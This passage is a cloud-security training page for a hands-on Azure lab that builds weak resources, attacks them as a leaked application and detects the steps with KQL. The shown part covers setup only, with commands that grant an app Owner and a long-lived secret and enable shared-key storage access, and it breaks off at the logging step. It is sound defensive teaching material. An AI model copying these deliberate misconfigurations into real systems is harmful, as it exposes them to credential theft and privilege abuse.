@@ -1,0 +1,823 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="index, follow, max-snippet:-1, max-image-preview:large">
+    <meta name="description"
+        content="Build a small, weak Azure setup, attack it by hand with az commands as a leaked app, find each step in the logs with KQL, then fix it and remove it all.">
+    <meta name="author" content="Shawn Nunley">
+    <meta name="keywords"
+        content="Azure security lab, Azure home lab, KQL detection, Azure Activity Log, Key Vault logging, service principal attack, Entra ID audit logs, Log Analytics, storage account keys">
+    <title>Break and Detect in Azure: A Hands-On Lab With KQL - CSOH</title>
+
+    <link rel="canonical" href="https://csoh.org/homelab/break-and-detect-azure.html">
+    <link rel="alternate" hreflang="en-US" href="https://csoh.org/homelab/break-and-detect-azure.html">
+    <link rel="alternate" hreflang="x-default" href="https://csoh.org/homelab/break-and-detect-azure.html">
+    <link rel="alternate" type="application/rss+xml" title="CSOH Cloud Security News" href="/feed.xml">
+    <link rel="icon" type="image/png" href="/favicon.png">
+    <link rel="manifest" href="/manifest.json">
+    <link rel="author" type="text/plain" href="/humans.txt">
+    <meta name="theme-color" content="#0f172a">
+    <meta name="apple-mobile-web-app-title" content="CSOH">
+
+    <meta property="og:title" content="Break and Detect in Azure: A Hands-On Lab With KQL - CSOH">
+    <meta property="og:description"
+        content="Build a small, weak Azure setup, attack it by hand with az commands as a leaked app, find each step in the logs with KQL, then fix it and remove it all.">
+    <meta property="og:site_name" content="Cloud Security Office Hours">
+    <meta property="og:locale" content="en_US">
+    <meta property="og:type" content="article">
+    <meta property="article:published_time" content="2026-12-29">
+    <meta property="article:modified_time" content="2026-12-29">
+    <meta property="article:author" content="Shawn Nunley">
+    <meta property="article:section" content="Home Lab">
+    <meta property="article:tag" content="Azure">
+    <meta property="article:tag" content="Home Lab">
+    <meta property="article:tag" content="Detection Engineering">
+    <meta property="article:tag" content="KQL">
+    <meta property="og:url" content="https://csoh.org/homelab/break-and-detect-azure.html">
+    <meta property="og:image" content="https://csoh.org/img/og/cloud-security-home-lab.jpg">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="Break and Detect in Azure: A Hands-On Lab With KQL">
+    <meta name="twitter:description"
+        content="Build a small, weak Azure setup, attack it by hand with az commands as a leaked app, find each step in the logs with KQL, then fix it and remove it all.">
+    <meta name="twitter:image" content="https://csoh.org/img/og/cloud-security-home-lab.jpg">
+
+    <link rel="preconnect" href="https://github.com" crossorigin>
+    <link rel="dns-prefetch" href="https://github.com">
+
+    <script defer src="/theme.js?v=86e5567e" integrity="sha384-cZ16bP0Ft6mGnA0PITmXJ4RzSrKplKNa7sxasHtCF7PhgE7Cm8IqiS1RQsgWm/SX"></script>
+    <link rel="preload" href="/style.css?v=c9be7417" as="style"
+        integrity="sha384-61AlYJ7QRJcasJJDFmVvNSTRpSLHdFgzx+DxnE4jUo+A/syHaTZfLlLjdWGy/W6h">
+    <link rel="stylesheet" href="/style.css?v=c9be7417"
+        integrity="sha384-61AlYJ7QRJcasJJDFmVvNSTRpSLHdFgzx+DxnE4jUo+A/syHaTZfLlLjdWGy/W6h">
+
+    <script type="application/ld+json">
+    {
+      "@context": "https://schema.org",
+      "@type": "HowTo",
+      "name": "Break and Detect in Azure: A Hands-On Lab With KQL",
+      "description": "Build a small, weak Azure setup, attack it by hand with az commands as a leaked app, find each step in the logs with KQL, then fix it and remove it all.",
+      "author": {
+        "@type": "Person",
+        "@id": "https://csoh.org/about-shawn-nunley.html#shawn-nunley",
+        "name": "Shawn Nunley",
+        "url": "https://csoh.org/about-shawn-nunley.html"
+      },
+      "publisher": {
+        "@type": "Organization",
+        "name": "Cloud Security Office Hours",
+        "logo": {
+          "@type": "ImageObject",
+          "url": "https://csoh.org/banner.png"
+        }
+      },
+      "datePublished": "2026-12-29",
+      "dateModified": "2026-12-29",
+      "mainEntityOfPage": "https://csoh.org/homelab/break-and-detect-azure.html",
+      "speakable": {
+        "@type": "SpeakableSpecification",
+        "cssSelector": ["h1", "main p:first-of-type"]
+      },
+      "image": "https://csoh.org/img/og/cloud-security-home-lab.jpg",
+      "step": [
+        {
+          "@type": "HowToStep",
+          "position": 1,
+          "name": "Set a budget and open the lab",
+          "text": "In the Azure portal, search for Cost Management, open Budgets, and add a small monthly budget on the subscription with an email alert."
+        },
+        {
+          "@type": "HowToStep",
+          "position": 2,
+          "name": "Deploy the weak setup",
+          "text": "First the storage account, with one fake file in it."
+        },
+        {
+          "@type": "HowToStep",
+          "position": 3,
+          "name": "Turn on the logs",
+          "text": "Azure splits its records by where a request goes, which decides what each query can see."
+        },
+        {
+          "@type": "HowToStep",
+          "position": 4,
+          "name": "Make some normal traffic, and wait",
+          "text": "Read your own secret and file once, as yourself."
+        },
+        {
+          "@type": "HowToStep",
+          "position": 5,
+          "name": "Attack it",
+          "text": "You are now someone who found APP_ID and CLIENT_SECRET in a leaked pipeline file."
+        },
+        {
+          "@type": "HowToStep",
+          "position": 6,
+          "name": "Find each step",
+          "text": "Wait about 20 minutes, then run these one at a time in the workspace."
+        },
+        {
+          "@type": "HowToStep",
+          "position": 7,
+          "name": "Fix it, then attack again",
+          "text": "Take away the roles. Remove the attacker's grant and the Owner role."
+        }
+      ]
+    }
+    </script>
+    <script type="application/ld+json">
+    {
+      "@context": "https://schema.org",
+      "@type": "BreadcrumbList",
+      "itemListElement": [
+        {"@type": "ListItem", "position": 1, "name": "Home", "item": "https://csoh.org/"},
+        {"@type": "ListItem", "position": 2, "name": "Home Lab", "item": "https://csoh.org/cloud-security-home-lab.html"},
+        {"@type": "ListItem", "position": 3, "name": "Break and Detect (Azure)", "item": "https://csoh.org/homelab/break-and-detect-azure.html"}
+      ]
+    }
+    </script>
+  <noscript><link rel="stylesheet" href="/noscript.css?v=4592ba4a" integrity="sha384-5vbHHn82qoUMZ/z6znApKLHI0SsKaaCRd3vPTP04ArZdsy0xdeYHV5fG9rENlKyy"></noscript>
+</head>
+
+<body class="js-enabled">
+    <a href="#main-content" class="skip-link">Skip to main content</a>
+
+    <header>
+        <div class="header-content">
+            <div class="logo">
+                <a href="/" class="logo-link">
+                    <svg class="logo-mark" viewBox="0 0 32 32" width="32" height="32" role="img" aria-label="CSOH logo"><defs><linearGradient id="lm-cloud" x1="0" y1="0" x2="1" y2="1"><stop offset="0%" stop-color="#7dd3fc"/><stop offset="100%" stop-color="#0284c7"/></linearGradient></defs><path d="M7 19 a4 4 0 0 1 4-4 a6 6 0 0 1 11 0 a3.5 3.5 0 0 1 3.5 3.5 a3.5 3.5 0 0 1 -3.5 3.5 H8 a3.5 3.5 0 0 1 -1-7 z" fill="url(#lm-cloud)"/><path d="M11 13 L21 13 L21 18 a5 5.5 0 0 1 -5 5 a5 5.5 0 0 1 -5 -5 z" fill="#f59e0b"/><path d="M13.5 16.7 L15.3 18.4 L18.6 15" stroke="#fff" stroke-width="1.5" fill="none" stroke-linecap="round" stroke-linejoin="round"/></svg>
+                    <div class="logo-title">CSOH</div>
+                </a>
+                <p>Cloud Security Office Hours</p>
+            </div>
+            <a href="https://csoh.kit.com/39feb4f397" class="nav-cta nav-cta--mobile" target="_blank" rel="noopener noreferrer"><span class="nav-cta__lead">Get the </span>Zoom link</a>
+            <button class="hamburger" aria-label="Toggle navigation" aria-controls="site-nav" aria-expanded="false">☰</button>
+            <button class="theme-toggle" aria-label="Switch to dark mode" data-theme-icon="dark"><svg class="theme-icon-moon" viewBox="0 0 24 24" width="18" height="18" aria-hidden="true" focusable="false"><path fill="currentColor" d="M17.5 14.2A7.2 7.2 0 0 1 9.8 6.5 7.5 7.5 0 1 0 17.5 14.2z"/></svg><svg class="theme-icon-sun" viewBox="0 0 24 24" width="18" height="18" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4.2" fill="currentColor"/><path fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" d="M12 2.5v2.2M12 19.3v2.2M2.5 12h2.2M19.3 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M5.1 18.9l1.6-1.6M17.3 6.7l1.6-1.6"/></svg></button>
+            <nav id="site-nav" aria-label="Main">
+                <ul>
+                    <li class="has-dropdown has-mega">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Learn <span class="caret" aria-hidden="true">▾</span></button>
+                      <div class="dropdown-menu mega-menu mega-3col">
+                        <div class="mega-col">
+                          <span class="mega-heading">Foundations</span>
+                          <ul>
+                            <li><a href="../what-is-cloud-security.html">What is Cloud Security?</a></li>
+                            <li><a href="../shared-responsibility-model.html">Shared Responsibility</a></li>
+                            <li><a href="../cspm-vs-cnapp.html">CSPM vs CNAPP</a></li>
+                            <li><a href="../cloud-security-best-practices.html">Best Practices</a></li>
+                            <li><a href="../vendor-landscape.html">Vendor Landscape</a></li>
+                            <li><a href="../glossary.html">Glossary</a></li>
+                            <li><a href="../faq.html">FAQ</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">By Cloud</span>
+                          <ul>
+                            <li><a href="../aws-security.html">AWS Security</a></li>
+                            <li><a href="../azure-security.html">Azure Security</a></li>
+                            <li><a href="../gcp-security.html">GCP Security</a></li>
+                            <li><a href="../cloud-security-comparison.html">AWS vs Azure vs GCP</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">The subject</span>
+                          <ul>
+                            <li class="mega-featured"><a href="../learning-path.html">Learning Path<span class="mega-tag">New to this, or changing careers</span></a></li>
+                            <li class="mega-featured"><a href="../cloud-security-how-to.html">How-To Guides<span class="mega-tag">OPA &middot; regex &middot; jq &middot; Sigma</span></a></li>
+                            <li><a href="../iam.html">IAM &amp; identity</a></li>
+                            <li><a href="../topics.html#workloads">Workloads</a></li>
+                            <li><a href="../topics.html#detect-respond">Detection &amp; response</a></li>
+                            <li><a href="../cloud-logging.html">Logging &amp; telemetry</a></li>
+                            <li><a href="../working-a-finding.html">Working a finding</a></li>
+                            <li><a href="../software-supply-chain.html">Software supply chain</a></li>
+                          </ul>
+                        </div>
+                        <a class="mega-all" href="../topics.html">Browse every topic <span class="mega-all-arrow" aria-hidden="true">&rarr;</span></a>
+                      </div>
+                    </li>
+                    <li class="has-dropdown">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Resources <span class="caret" aria-hidden="true">▾</span></button>
+                      <ul class="dropdown-menu">
+                        <li><a href="../resources.html">Browse All Resources</a></li>
+                        <li><a href="../resources-security-tools.html">Security Tools</a></li>
+                        <li><a href="../resources-labs-training.html">Labs &amp; Training</a></li>
+                        <li><a href="../resources-certifications.html">Certifications</a></li>
+                        <li><a href="../ctfs.html">CTF Challenges</a></li>
+                        <li><a href="../resources-ai-security.html">AI Security</a></li>
+                        <li><a href="../resources-job-search.html">Job Search</a></li>
+                        <li><a href="../resources-newsletters.html">Newsletters</a></li>
+                        <li><a href="../resources-github-projects.html">GitHub Projects</a></li>
+                        <li><a href="../cloud-security-reading-list.html">Reading List</a></li>
+                        <li><a href="../chat-resources.html">Chat Resources</a></li>
+                        <li><a href="../contribute-resources.html">Add a Resource</a></li>
+                      </ul>
+                    </li>
+                    <li class="has-dropdown">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Threat Intel <span class="caret" aria-hidden="true">▾</span></button>
+                      <ul class="dropdown-menu">
+                        <li><a href="../news.html">News</a></li>
+                        <li><a href="../threat-research.html">Threat Research</a></li>
+                        <li><a href="../breach-timeline.html">Breach Kill Chains</a></li>
+                        <li><a href="../breach-kill-chain-index.html">Kill Chain Index</a></li>
+                        <li><a href="../breach-kill-chain-decks.html">Kill Chain Slide Decks</a></li>
+                        <li><a href="../cloud-breach-year-in-review.html">Year in Review</a></li>
+                      </ul>
+                    </li>
+                    <li class="has-dropdown has-mega">
+                      <button class="dropdown-toggle active" aria-expanded="false" aria-haspopup="true">Careers <span class="caret" aria-hidden="true">▾</span></button>
+                      <div class="dropdown-menu mega-menu mega-3col">
+                        <div class="mega-col">
+                          <span class="mega-heading">Getting Started</span>
+                          <ul>
+                            <li><a href="../breaking-into-cloud-security.html">Breaking In</a></li>
+                            <li><a href="../learning-path.html">Learning Path</a></li>
+                            <li><a href="../cloud-security-certifications.html">Certifications</a></li>
+                            <li><a href="../cloud-security-degree-programs.html">Degree Programs</a></li>
+                            <li><a href="../cloud-security-home-lab.html" aria-current="page">Home Lab</a></li>
+                            <li><a href="../cloud-security-portfolio-projects.html">Portfolio Projects</a></li>
+                            <li><a href="../cloud-security-reading-list.html">Reading List</a></li>
+                            <li><a href="../cloud-security-interview-questions.html">Interview Questions</a></li>
+                            <li><a href="../cloud-security-resume-guide.html">Resume Guide</a></li>
+                            <li><a href="../mentorship.html">Mentorship</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Engineering Roles</span>
+                          <ul>
+                            <li><a href="../cloud-security-engineer.html">Cloud Security Engineer</a></li>
+                            <li><a href="../cloud-security-architect.html">Security Architect</a></li>
+                            <li><a href="../cloud-security-platform-engineer.html">Platform / Security SRE</a></li>
+                            <li><a href="../cloud-security-appsec-engineer.html">AppSec / IaC Engineer</a></li>
+                            <li><a href="../cloud-security-cnapp-analyst.html">CSPM / CNAPP Analyst</a></li>
+                            <li><a href="../cloud-security-iam-architect.html">IAM / Identity Architect</a></li>
+                            <li><a href="../cloud-security-ai-security-engineer.html">AI Security Engineer</a></li>
+                            <li><a href="../cloud-security-leader.html">Security Leader / Manager</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Specialist &amp; Field Roles</span>
+                          <ul>
+                            <li><a href="../cloud-security-detection-engineer.html">Detection Engineer</a></li>
+                            <li><a href="../cloud-security-soc-analyst.html">SOC Analyst</a></li>
+                            <li><a href="../cloud-security-incident-responder.html">Incident Responder (DFIR)</a></li>
+                            <li><a href="../cloud-security-penetration-tester.html">Penetration Tester / Red Team</a></li>
+                            <li><a href="../cloud-security-grc-engineer.html">GRC / Compliance Engineer</a></li>
+                            <li><a href="../cloud-security-sales-engineer.html">Sales Engineer</a></li>
+                            <li><a href="../cloud-security-customer-success-engineer.html">Customer Success Engineer</a></li>
+                          </ul>
+                        </div>
+                        <a class="mega-all" href="../cloud-security-careers.html">All career guides <span class="mega-all-arrow" aria-hidden="true">&rarr;</span></a>
+                      </div>
+                    </li>
+                    <li class="has-dropdown has-mega">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Community <span class="caret" aria-hidden="true">▾</span></button>
+                      <div class="dropdown-menu mega-menu mega-4col">
+                        <div class="mega-col">
+                          <span class="mega-heading">Live</span>
+                          <ul>
+                            <li><a href="../sessions.html">Friday Zoom Sessions</a></li>
+                            <li><a href="../calendar.html">Calendar</a></li>
+                            <li><a href="../community.html">Community &amp; Signal</a></li>
+                            <li><a href="../conferences.html">Conferences</a></li>
+                            <li><a href="../present.html">Present at CSOH</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Archive</span>
+                          <ul>
+                            <li><a href="../meetings.html">Meeting Recaps</a></li>
+                            <li><a href="../presentations.html">Presentations</a></li>
+                            <li><a href="../speakers.html">Guest Speakers</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Session Digests</span>
+                          <ul>
+                            <li class="mega-featured"><a href="../what-practitioners-think.html">What Practitioners Think<span class="mega-tag">All the session digests</span></a></li>
+                            <li><a href="../what-practitioners-think-about-ai-security.html">AI Security</a></li>
+                            <li><a href="../what-breaking-into-cloud-security-really-takes.html">Breaking In</a></li>
+                            <li><a href="../what-practitioners-think-about-vulnerability-management.html">Vulnerability Management</a></li>
+                            <li><a href="../what-practitioners-think-about-supply-chain-security.html">Supply Chain</a></li>
+                            <li><a href="../what-practitioners-think-about-security-regulation.html">Regulation</a></li>
+                            <li><a href="../what-practitioners-think-about-security-conferences.html">Attending Conferences</a></li>
+                            <li><a href="../what-practitioners-think-about-human-risk.html">Human Risk</a></li>
+                            <li><a href="../what-practitioners-think-about-identity.html">Identity &amp; Passwords</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Connect</span>
+                          <ul>
+                            <li><a href="mailto:admin@csoh.org">Contact</a></li>
+                            <li><a href="https://csoh.kit.com/39feb4f397" target="_blank" rel="noopener noreferrer">Mailing List</a></li>
+                            <li><a href="https://github.com/CloudSecurityOfficeHours/csoh.org" target="_blank" rel="noopener noreferrer">GitHub</a></li>
+                            <li><a href="../cloud-deployment.html">How We Deploy</a></li>
+                            <li><a href="../how-csoh-org-is-secured.html">How We Secure It</a></li>
+                            <li><a href="../whats-new.html">What's New</a></li>
+                            <li><a href="../rss.html">RSS Feed</a></li>
+                            <li><a href="../contribute.html">Contribute</a></li>
+                          </ul>
+                        </div>
+                      </div>
+                    </li>
+                    <li class="nav-coffee-item"><a href="https://buymeacoffee.com/csoh" class="nav-coffee" target="_blank" rel="noopener noreferrer" title="Support CSOH on Buy Me a Coffee" aria-label="Support CSOH on Buy Me a Coffee"><span class="nav-coffee-icon" aria-hidden="true"><svg class="nav-icon" viewBox="0 0 16 16" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linecap="round" stroke-linejoin="round" focusable="false"><path d="M2.8 6.2h8.4v3.4a3.6 3.6 0 0 1-3.6 3.6H6.4a3.6 3.6 0 0 1-3.6-3.6z"/><path d="M11.2 7.3h1.3a1.75 1.75 0 0 1 0 3.5h-1.3"/><path d="M5.6 2.2v1.7M8.4 2.2v1.7"/></svg></span> <span class="nav-coffee-label">Support</span></a></li>
+                    <li class="nav-cta-item"><a href="https://csoh.kit.com/39feb4f397" class="nav-cta" target="_blank" rel="noopener noreferrer">Get the Zoom link →</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <nav class="breadcrumb-nav" aria-label="Breadcrumb">
+        <ol>
+            <li><a href="../index.html">Home</a></li>
+            <li><a href="../cloud-security-home-lab.html">Home Lab</a></li>
+            <li><span aria-current="page">Break and Detect (Azure)</span></li>
+        </ol>
+    </nav>
+
+    <section class="hero hero--compact">
+        <picture><source srcset="../banner.webp" type="image/webp"><img src="../banner.png" alt="Cloud Security Office Hours Banner" width="1200" height="400" class="hero-img" decoding="async" loading="eager"></picture>
+        <h1>Break and detect in Azure</h1>
+        <p>Play a stolen application credential against your own Azure subscription, then find every step you took in the logs.</p>
+          <div class="cta-buttons">
+            <a href="#deliverables" class="btn btn-primary">What you will build</a>
+            <a href="../azure-security.html" class="btn btn-secondary">Azure security guide</a>
+          </div>
+    </section>
+
+    <main class="container contribute-article" id="main-content">
+
+        <p class="page-meta"><time datetime="2026-12-29">Last updated <strong>2026-12-29</strong></time> &middot; <a href="../about-shawn-nunley.html" rel="author">By Shawn Nunley</a> &middot; <a href="https://github.com/CloudSecurityOfficeHours/csoh.org/blob/main/homelab/break-and-detect-azure.html" target="_blank" rel="noopener noreferrer">View source on GitHub</a></p>
+
+        <div class="info-box--blue">
+            <p><strong>The 30-second version:</strong> You give an application too much access and a password that lasts a year. You turn on three logs. Then you sign in as that application, open a Key Vault, copy a storage key, read a file and leave two ways back in. You find those steps with queries in KQL (Kusto Query Language, which Azure logs are searched with), fix each weakness, and delete everything.</p>
+            <p><strong>Time:</strong> allow half a day, much of it waiting for logs &nbsp;&middot;&nbsp; <strong>Difficulty:</strong> Intermediate &nbsp;&middot;&nbsp; <strong>Stack:</strong> Azure (free or pay-as-you-go) &middot; Azure CLI &middot; Log Analytics &middot; KQL</p>
+            <p><strong>Not run end to end.</strong> The commands were checked against Microsoft's documentation and the Azure CLI's built-in help, and the queries against Microsoft's table reference. We have not run the whole lab in a live subscription. If something differs for you, <a href="../contribute.html">please tell us</a>.</p>
+        </div>
+
+        <div class="highlight-box">
+            <p><strong>Authorization and safety.</strong> This lab puts deliberately weak resources in a <em>real</em> Azure subscription and attacks them. Use a throwaway subscription that you own, in a tenant (the Microsoft Entra ID directory behind it) that you also own. Never use a work or school tenant: the lab creates an application there and adds credentials to it. Store only fake data, and remove everything the same day.</p>
+        </div>
+
+        <div class="toc">
+            <h2>On this page</h2>
+            <ol>
+                <li><a href="#intro">What the lab copies</a></li>
+                <li><a href="#deliverables">What you will build</a></li>
+                <li><a href="#prereqs">Prerequisites</a></li>
+                <li><a href="#steps">Step-by-step</a></li>
+                <li><a href="#gaps">What did the logs miss?</a></li>
+                <li><a href="#teardown">Tear it all down</a></li>
+                <li><a href="#mistakes">Common mistakes</a></li>
+                <li><a href="#next">Where next</a></li>
+            </ol>
+        </div>
+
+        <section id="intro">
+            <h2>What the lab copies</h2>
+            <p>The main attack steps come from incidents on this site. In the <a href="../breaches/beginner/artex-github-secrets-azure.html">ARTEX kill chain</a>, attackers signed in to Azure as an application whose secret had leaked, and read its Key Vaults. In the <a href="../breaches/beginner/storm-2949-entra-sspr.html">Storm-2949 kill chain</a>, they changed who could open a vault, read what was in it, and asked Azure for storage keys. In the <a href="../breaches/beginner/storm-0501-cloud-ransomware.html">Storm-0501 kill chain</a>, they gave themselves more roles.</p>
+            <p>None of that needs malware. The steps are ordinary <code>az</code> commands run by the wrong person, so the place to catch it is the logs. This is the Azure counterpart of <a href="break-and-detect-aws.html">Break and detect in AWS</a>, and you do not need to have done that one.</p>
+        </section>
+
+        <section id="deliverables">
+            <h2>What you will build</h2>
+            <ul>
+                <li>A resource group (a folder for Azure resources) holding a storage account, a Key Vault with a fake password, and a managed identity.</li>
+                <li>An app registration, which is an identity for software, with a long-lived secret and the Owner role on that resource group.</li>
+                <li>A Log Analytics workspace, the database your logs land in, fed by three log sources.</li>
+                <li>Six detections in KQL, each one tried against something you did yourself.</li>
+                <li>A fix for each weakness, retested as the attacker.</li>
+            </ul>
+        </section>
+
+        <section id="prereqs">
+            <h2>Prerequisites</h2>
+            <ul>
+                <li>A throwaway Azure subscription where you are Owner, in a tenant where you can create app registrations. If you signed up for it yourself, you have both. The <a href="../cloud-security-home-lab.html#azure">home-lab guide</a> covers signing up.</li>
+                <li>The <a href="https://learn.microsoft.com/en-us/cli/azure/install-azure-cli" target="_blank" rel="noopener noreferrer">Azure CLI</a>, in a bash or zsh terminal with <code>openssl</code>. The commands here were checked against version 2.94.1, and <code>az version</code> prints yours. On Windows, use Windows Subsystem for Linux.</li>
+                <li>A little KQL. If <code>where</code> and <code>summarize</code> are new to you, read the first half of <a href="../howto/kusto-kql.html">the KQL guide</a> first.</li>
+            </ul>
+
+            <h3>What costs money</h3>
+            <p>The lab has no virtual machine and nothing that bills by the hour. Prices per gigabyte and per operation vary by region, so check the linked pages for yours.</p>
+            <div class="comparison-table"><table>
+                <thead><tr><th scope="col">Part</th><th scope="col">What Microsoft charges</th></tr></thead>
+                <tbody>
+                    <tr><th scope="row">Log Analytics</th><td>The first 5 GB a month per billing account is free, with 31 days of retention included. After that you pay per GB. Activity Log data is free to ingest. (<a href="https://azure.microsoft.com/en-us/pricing/details/monitor/" target="_blank" rel="noopener noreferrer">Azure Monitor pricing</a>)</td></tr>
+                    <tr><th scope="row">Key Vault</th><td>Secret operations are billed per 10,000. You will make a few dozen. (<a href="https://azure.microsoft.com/en-us/pricing/details/key-vault/" target="_blank" rel="noopener noreferrer">Key Vault pricing</a>)</td></tr>
+                    <tr><th scope="row">Storage account</th><td>Stored data and operations. You store one file of a few bytes. (<a href="https://azure.microsoft.com/en-us/pricing/details/storage/blobs/" target="_blank" rel="noopener noreferrer">Blob Storage pricing</a>)</td></tr>
+                    <tr><th scope="row">Managed identity</th><td><a href="https://learn.microsoft.com/en-us/entra/identity/managed-identities-azure-resources/overview" target="_blank" rel="noopener noreferrer">No extra cost</a>.</td></tr>
+                </tbody>
+            </table></div>
+
+            <h3>Which logs need a licence</h3>
+            <p>Everything you must do here works on the free edition of Entra ID. Three things around it do not come with that edition:</p>
+            <ul>
+                <li><strong>Exporting sign-in logs</strong> to a workspace <a href="https://learn.microsoft.com/en-us/azure/sentinel/connect-azure-active-directory" target="_blank" rel="noopener noreferrer">needs Entra ID P1 or P2</a>. You can still read them in the portal. Audit logs, which record changes to users and applications, can be exported on any edition.</li>
+                <li><strong>Keeping Entra logs for longer.</strong> The free edition <a href="https://learn.microsoft.com/en-us/entra/identity/monitoring-health/reference-reports-data-retention" target="_blank" rel="noopener noreferrer">holds audit and sign-in logs for seven days</a>. P1 and P2 hold them for 30.</li>
+                <li><strong>Microsoft Graph activity logs</strong>, which record each request made to the directory's API, <a href="https://learn.microsoft.com/en-us/graph/microsoft-graph-activity-logs-overview" target="_blank" rel="noopener noreferrer">need P1 or P2</a>.</li>
+            </ul>
+        </section>
+
+        <section id="steps">
+            <h2>Step-by-step</h2>
+
+            <h3>1. Set a budget and open the lab</h3>
+            <p>In the Azure portal, search for <strong>Cost Management</strong>, open <strong>Budgets</strong>, and add a small monthly budget on the subscription with an email alert. The <a href="../cloud-security-home-lab.html#guardrails">guardrails section</a> suggests thresholds. Treat it as a late warning: Microsoft says cost data usually arrives within 8 to 24 hours and <a href="https://learn.microsoft.com/en-us/azure/cost-management-billing/costs/tutorial-acm-create-budgets" target="_blank" rel="noopener noreferrer">budgets are checked every 24 hours</a>. A budget does not stop anything. A new free account also has a <a href="https://learn.microsoft.com/en-us/azure/cost-management-billing/manage/spending-limit" target="_blank" rel="noopener noreferrer">spending limit</a>, on by default, which does. Pay-as-you-go has none.</p>
+            <p>Sign in, and read the subscription name before you go on.</p>
+<div class="code-block" data-lang="bash"><pre>mkdir -p ~/csoh-azure-lab &amp;&amp; cd ~/csoh-azure-lab
+az login
+az account show --query "{name:name, id:id, tenant:tenantId}" --output table</pre></div>
+            <p>If that is not the throwaway subscription, switch with <code>az account set --subscription</code> and its ID, and check again.</p>
+            <p>Next, save the lab's settings in a file. Storage accounts and vaults need names that nobody else in Azure is using, so the first line makes a random one. Change <code>eastus</code> if another region is closer.</p>
+<div class="code-block" data-lang="bash"><pre>cat &gt; lab.env &lt;&lt;EOF
+export LAB=csohlab$(openssl rand -hex 3)
+export RG=rg-csoh-lab
+export LOCATION=eastus
+export TENANT_ID=$(az account show --query tenantId --output tsv)
+EOF
+cat &gt;&gt; lab.env &lt;&lt;'EOF'
+atk() { AZURE_CONFIG_DIR="$HOME/csoh-azure-lab/attacker" az "$@"; }
+EOF
+. ./lab.env
+echo "$LAB"</pre></div>
+            <p>The <code>atk</code> function is the attacker. It runs <code>az</code> with <a href="https://learn.microsoft.com/en-us/cli/azure/azure-cli-configuration" target="_blank" rel="noopener noreferrer">its own configuration folder</a>, so it has its own sign-in. For the rest of the lab, <code>az</code> is you and <code>atk</code> is the thief. In a new terminal, run <code>. ~/csoh-azure-lab/lab.env</code> first.</p>
+            <p>A new subscription has to be told which services it will use. This can take a few minutes.</p>
+<div class="code-block" data-lang="bash"><pre>for P in KeyVault Storage ManagedIdentity OperationalInsights Insights; do
+  az provider register --namespace "Microsoft.$P" --wait
+done</pre></div>
+
+            <h3>2. Deploy the weak setup</h3>
+            <p>First the storage account, with one fake file in it. <code>--auth-mode key</code> makes the CLI fetch the account's master key and use that. It is a common habit, and one of the weaknesses.</p>
+<div class="code-block" data-lang="bash"><pre>az group create --name "$RG" --location "$LOCATION" --output none
+az storage account create --name "$LAB" --resource-group "$RG" \
+  --location "$LOCATION" --sku Standard_LRS --min-tls-version TLS1_2 \
+  --allow-blob-public-access false --allow-shared-key-access true \
+  --output none
+az storage container create --name loot --account-name "$LAB" --auth-mode key
+echo "FAKE customer export for the CSOH lab" &gt; loot.txt
+az storage blob upload --account-name "$LAB" --container-name loot \
+  --name loot.txt --file loot.txt --auth-mode key</pre></div>
+            <p>Now the vault. <code>--enable-rbac-authorization false</code> picks the older access policy model, where the vault keeps its own list of who may read it. New vaults <a href="https://learn.microsoft.com/en-us/azure/key-vault/general/access-control-default" target="_blank" rel="noopener noreferrer">default to role-based access control</a> (RBAC) from API version <code>2026-02-01</code>, and Microsoft still supports both, so older vaults like this one are still in use.</p>
+<div class="code-block" data-lang="bash"><pre>az keyvault create --name "$LAB" --resource-group "$RG" \
+  --location "$LOCATION" --retention-days 7 \
+  --enable-rbac-authorization false --output none
+az keyvault secret set --vault-name "$LAB" --name db-password \
+  --value "not-a-real-password" --output none
+az identity create --name csoh-lab-identity --resource-group "$RG" \
+  --location "$LOCATION" --output none</pre></div>
+            <p>Last, the application. It gets a secret with the CLI's default life of one year, and <strong>Owner</strong>, which can also hand out roles. The scope is this one resource group, so the damage stays in the lab.</p>
+<div class="code-block" data-lang="bash"><pre>APP_ID=$(az ad app create --display-name csoh-lab-deploy \
+  --sign-in-audience AzureADMyOrg --query appId --output tsv)
+az ad sp create --id "$APP_ID" --output none
+SP_OID=$(az ad sp show --id "$APP_ID" --query id --output tsv)
+RG_ID=$(az group show --name "$RG" --query id --output tsv)
+IDENTITY_OID=$(az identity show --name csoh-lab-identity \
+  --resource-group "$RG" --query principalId --output tsv)
+az role assignment create --assignee-object-id "$SP_OID" \
+  --assignee-principal-type ServicePrincipal --role Owner \
+  --scope "$RG_ID" --output none
+CLIENT_SECRET=$(az ad app credential reset --id "$APP_ID" \
+  --display-name pipeline --query password --output tsv)
+cat &gt;&gt; lab.env &lt;&lt;EOF
+export APP_ID=$APP_ID
+export SP_OID=$SP_OID
+export RG_ID=$RG_ID
+export IDENTITY_OID=$IDENTITY_OID
+EOF</pre></div>
+            <p>The application now has two IDs. <code>APP_ID</code> is the app registration. <code>SP_OID</code> is its service principal, the account in your tenant that holds the role. Azure's logs mostly show the second. The secret stays in this terminal and is not written to the file. If you close the window, run the <code>CLIENT_SECRET=</code> command again for a new one.</p>
+
+            <h3>3. Turn on the logs</h3>
